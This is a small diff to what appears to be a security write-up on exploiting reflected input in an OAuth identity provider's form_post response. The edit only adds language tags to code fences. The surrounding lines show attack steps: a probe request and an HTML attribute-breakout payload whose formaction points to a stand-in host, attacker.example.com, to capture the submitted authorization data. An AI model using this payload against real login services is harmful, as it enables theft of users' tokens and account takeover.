@@ -20,7 +20,7 @@ RP using this IdP.
 
 1. **Confirm reflection:**
 
-   ```
+   ```http
    GET /authorize?client_id=<id>&response_type=code&response_mode=form_post
      &redirect_uri=https://target.example.com/callback
      &scope=openid&state=PROBE123&nonce=test
@@ -30,7 +30,7 @@ RP using this IdP.
 
 1. **Break out of value attr:**
 
-   ```
+   ```text
    "><input type=submit value=Click! formaction=//attacker.example.com>
    ```
 
@@ -43,7 +43,7 @@ RP using this IdP.
 
 3. **Craft authorization URL:**
 
-   ```
+   ```text
    https://id.target.example.com/login
      ?client_id=<app_client_id>
      &response_type=token
